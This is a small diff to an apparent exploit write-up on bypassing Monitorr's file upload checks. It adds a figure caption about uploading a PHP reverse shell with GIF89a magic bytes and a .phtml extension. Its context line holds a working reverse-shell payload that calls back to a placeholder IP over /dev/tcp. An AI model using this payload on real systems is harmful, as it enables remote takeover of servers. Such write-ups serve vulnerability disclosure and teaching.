@@ -353,6 +353,7 @@ GIF89a<?php shell_exec("/bin/bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/443 0>&1'");
 
 ## 📸 Proof of Concept (PoC):
 ![Successful Upload via .jpg.phtml](./PoC/Screenshot_26.png)
+*Figure X: Bypassing file upload restrictions in Monitorr using Burp Suite Repeater (`GIF89a` magic bytes and `.phtml` extension) to upload a PHP reverse shell.*
 
 
 ### 3. Verifying & Triggering the Reverse Shell
